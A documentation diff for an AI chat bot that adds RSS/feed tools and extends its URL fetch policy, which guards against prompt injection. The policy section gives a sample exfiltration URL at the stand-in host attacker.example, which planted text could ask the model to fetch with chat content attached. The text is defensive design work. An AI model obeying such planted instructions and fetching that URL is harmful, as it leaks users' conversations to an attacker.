@@ -201,6 +201,8 @@ Ordinary chat replies always use the tool-capable chat workflow. The generation 
 - `datetime_math` for exact datetime diff, shift, weekday, and timezone conversion
 - `datetime_format` for compact user-facing timestamp formatting
 - `fetch_url_content` for opening links that matter to the conversation and reading search results, within the chat's URL fetch policy (see "URL fetch policy"; returns the article as Markdown when structure is available)
+- `read_feed` for reading an RSS, Atom or JSON feed: items newest first (title, link, publication time, a short plain-text summary), optionally only those after an RFC3339 `since`, up to 30 per call (default 10); within the chat's URL fetch policy
+- `find_feeds` for finding the feeds a web page advertises (`<link rel="alternate">`), or, when it advertises none, on `/feed` and `/rss.xml` of the same site; also within the URL fetch policy
 - `list_recent_images` for identifying recent image-bearing messages by `message_id` in the current chat/topic (while image recognition is enabled)
 - `analyze_image` for re-analyzing one of those images under the model's own focused prompt (while image recognition is enabled; each call is a paid recognition request)
 - `search_history` for indexed keyword and fuzzy full in-memory history lookup in the current chat/topic
@@ -327,31 +329,39 @@ admin UI (`🛠 Tools ▸ 🔍 Web`):
 ### URL fetch policy
 
 Text planted in a web page, a search result or a chat message can ask the model to request something like
-`https://attacker.example/?d=<chat content>`. The URL fetch policy limits which URLs `fetch_url_content` may open. It
-is a runtime setting (`URL fetching` in the `🛠 Tools` section) with a global value and a per-chat override:
+`https://attacker.example/?d=<chat content>`. The URL fetch policy limits which URLs `fetch_url_content`, `read_feed`
+and `find_feeds` may open. It is a runtime setting (`URL fetching` in the `🛠 Tools` section) with a global value and a per-chat override:
 
 | Value | Admin UI label | Behavior |
 |---|---|---|
 | `known_only` (default) | `Known links only` | Only URLs that already appear in a trusted source |
 | `unrestricted` | `Any URL` | Any URL that passes the network checks |
-| `off` | `Off` | The tool is not offered to the model, and a call to it is rejected |
+| `off` | `Off` | The tools are not offered to the model, and a call to one is rejected |
 
 Under `known_only` the trusted sources are:
 
 - messages of chat members still in the in-memory history of the current chat/topic, including hidden link targets;
 - the triggering message and the message it replies to, even after they have left history;
-- URLs returned by `search_web` in the current chat/topic (the newest 64, kept in memory only and dropped with the
-  conversation).
+- URLs returned by `search_web` in the current chat/topic and the exact URLs the feed tools return: the feeds
+  `find_feeds` lists and the item links `read_feed` lists (the newest 256 in all, kept in memory only and dropped with
+  the conversation).
 
-Never trusted: the bot's own messages, history summaries, links inside fetched pages and MCP tool results.
+Never trusted: the bot's own messages, history summaries, links inside fetched pages (other than the feed URLs and item
+links the feed tools return) and MCP tool results.
 
 The whole URL has to match. Only letter case of the scheme and host, a default port and the `#fragment` are ignored,
 and the request is made in that normalized form. Redirects of a permitted URL are followed with the usual per-hop
 network checks. `/summarize` and the auto-summarizer fetch URLs that users supplied and are not affected.
 
 What `known_only` costs: the model cannot open a URL from memory, cannot follow a link from one fetched page to the
-next, and cannot open links that have left history, were written without `http://` or `https://`, or that it rewrote
-(for example by dropping tracking parameters). A restart clears history and remembered search results.
+next (except the item links `read_feed` returned), and cannot open links that have left history, were written without
+`http://` or `https://`, or that it rewrote (for example by dropping tracking parameters). A restart clears history and
+remembered search and feed URLs.
+
+Feed content is written by whoever runs the feed, so the item links of a feed count as trusted exactly like search
+results do: the model can open the links `read_feed` showed it, and only those. The two extra addresses `find_feeds`
+tries when a page advertises no feed (`/feed` and `/rss.xml` on the page's own site) are fixed by the bot, not composed
+by the model; the fetch network checks apply to them as to every request.
 
 This narrows the leak, it does not close it: someone who can plant several URLs in a trusted source can still learn a
 little from which one gets fetched. Messages of other bots count as chat messages, and so does a bot reply that a
